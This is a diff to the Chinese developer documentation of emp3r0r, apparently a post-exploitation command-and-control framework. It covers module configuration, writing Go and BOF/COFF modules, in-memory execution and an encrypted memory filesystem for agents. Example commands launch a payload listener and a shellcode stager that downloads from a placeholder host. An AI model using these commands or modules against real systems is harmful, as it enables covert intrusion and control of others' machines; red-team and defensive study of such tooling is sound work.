@@ -12,29 +12,29 @@
   "entry": "路径或命令", // 入口点 (脚本路径、可执行文件名称等)
   "args": [
     // 可选的通用参数
-    { "name": "arg1", "type": "string|int|bool|binary", "default": "" }
+    { "name": "arg1", "type": "string|int|bool|binary", "default": "" },
   ],
 
   "script": {
     // 用于脚本模块
     "lang": "bash|powershell|python",
     "source": "inline|url|file",
-    "body": "..."
+    "body": "...",
   },
 
   "binary": {
     // 用于原生二进制文件
     "source": "URL 或本地路径",
     "filename": "可选的覆盖名称",
-    "workdir": "可选的工作目录"
+    "workdir": "可选的工作目录",
   },
 
   "coff": {
     // 用于 COFF/BOF 模块 (由 praetorian-inc/goffloader 驱动)
     "source": "URL 或本地路径到 .o 文件",
     "export": "导出函数名称", // 例如 "main" 或 "go"
-    "args": [{ "name": "pid", "WireType": "INT", "Value": 123 }]
-  }
+    "args": [{ "name": "pid", "WireType": "INT", "Value": 123 }],
+  },
 }
 ```
 
@@ -43,6 +43,65 @@
 - `type` 选择使用的部分 (`script`, `binary`, 或 `coff`)。
 - `coff.args` 映射到 `ResolvedCoffArg` 并支持 `WireType`: `LPSTR`, `LPWSTR`, `INT`, `DWORD`, `QWORD`, `SIZE_T`, `HANDLE`, `PORT`, `UINT`, `BOOL`, `BINARY`。
 - `source` 可以是 HTTPS 或捆绑路径。
+
+## 运行方式
+
+模块会作为控制台中的根命令暴露，命令名就是模块的字面 `name` 值。直接带标志运行即可：
+
+```bash
+<module_name> --flag value --other-flag value
+```
+
+示例：
+
+```bash
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080 --LISTENER_TYPE http
+```
+
+模块名和模块标志会通过 Cobra/Carapace 进行补全。带固定可选值的标志也应补全其允许值。
+
+## 开发 Go 模块
+
+emp3r0r 中的 Go 模块通常有两种形态。
+
+### 形态 A：内置 Go 模块（在 agent 侧由 Go 命令处理）
+
+这是 `listener`、`file_server` 等内置模块使用的模式。
+
+1. 在 `core/internal/def/modules.go` 中定义模块元数据和选项。
+2. 在 `core/internal/cc/modules/go_module_registry.go` 里把模块映射到对应 C2 命令。
+3. 在 `core/internal/agent/handler/c2cmd.go` 或 `core/internal/agent/handler/c2cmd_linux.go` 中实现 agent 侧 Cobra 命令处理逻辑。
+
+代码库示例：
+
+- 模块元数据（`Type: "go"`, `Exec: "built-in"`）：`core/internal/def/modules.go`
+- 自动运行器映射（`builtInGoModules`）：`core/internal/cc/modules/go_module_registry.go`
+- agent 执行处理函数（`runListener`、`runFileServer` 等）：`core/internal/agent/handler/c2cmd_runners.go`
+
+当你希望模块成为一等内置能力、而不是 `core/modules/` 下的自定义目录模块时，建议使用该模式。
+
+### 形态 B：自定义模块中构建 Go 产物
+
+自定义模块通过 `core/modules/<module_name>/config.json` 加载，`build` 字段可在 C2 侧执行任意构建命令（包括 Go 构建）。
+
+典型流程：
+
+1. 创建 `core/modules/<module_name>/config.json`。
+2. 在 `build` 中写 Go 构建命令，例如 `go build -o module.bin ./cmd/module`。
+3. 将生成文件名写入 `agent_config.files`。
+4. 选择运行类型：
+
+- Linux 内存执行程序通常使用 `agent_config.type: "elf"`。
+- `agent_config.type: "coff"` 仅用于 BOF/COFF 对象模块。
+
+5. 在 `parameters` 与 `invocation.argv` 中定义参数传递。
+
+相关加载/运行代码：
+
+- 自定义模块加载器：`core/internal/cc/modules/modcustom.go`
+- agent 侧运行分发（`python`、`bash`、`elf`、`coff` 等）：`core/internal/agent/modules/mod.go`
+- JSON 解析/校验示例（含 Go 类型样例）：`core/internal/cc/modules/modcustom_test.go`
 
 最小 COFF 示例：
 
@@ -80,14 +139,50 @@ JSON 模式与 COFF 模块保持一致：
 }
 ```
 
+## 开发 BOF 模块
+
+本仓库中的 BOF 模块本质上是普通模块目录 + `agent_config.type: "coff"` + 被 `agent_config.files` 引用的 `.o` 对象文件。
+
+建议步骤：
+
+1. 创建 `core/modules/<module_name>/`。
+2. 添加源码与 `Makefile`，输出 `.o` 文件。
+3. 配置 `config.json`：
+   - `agent_config.type: "coff"`
+   - `agent_config.files: ["<你的对象文件>.o"]`
+   - `invocation.coff.export` 指向导出符号（通常是 `go`）
+   - `invocation.coff.args` 将模块参数映射为 BOF wire type
+4. 可选：设置 `build: "make"`，在控制台执行模块前自动构建。
+
+代码库示例：
+
+- Linux Hello BOF 模块：
+  - `core/modules/hello_linux/config.json`
+  - `core/modules/hello_linux/hello_linux.c`
+  - `core/modules/hello_linux/Makefile`
+- Linux 进程句柄 BOF 模块：
+  - `core/modules/process_list_handles_linux/config.json`
+  - `core/modules/process_list_handles_linux/process_list_handles_linux.c`
+  - `core/modules/process_list_handles_linux/Makefile`
+- Windows BOF 模块配置/产物：
+  - `core/modules/process_list_handles/config.json`
+  - `core/modules/process_list_handles/ProcessListHandles.x64.o`
+
+运行时实现：
+
+- Linux COFF 执行路径：`core/internal/agent/modules/coff_linux.go`
+- Windows COFF 执行路径：`core/internal/agent/modules/coff_windows.go`
+
 ## 内存辅助功能
 
 ### 系统信息 (`sysinfo`)
+
 `sysinfo` 命令 (或者 agent 端的 `!sysinfo`) 提供目标系统的全面概览，包括操作系统详情、硬件信息和网络配置，所有这些都以极小的开销收集。
 
 ### 内存支持的文件系统 (`mem://`)
+
 emp3r0r 为 agent 操作实现了一个透明的、由内存支持的文件系统。
+
 - **前缀**：使用 `mem://` 前缀来指定内存存储 (例如 `put local_file mem://remote_name`)。
 - **加密**：文件在内存中透明加密。
 - **自动溢出**：如果内存消耗超过限制，文件会自动溢出到加密的磁盘存储中。
-- **PTY 支持**：内存中的 ELF 执行支持完整的 PTY，允许为完全从内存运行的工具提供交互式 shell。
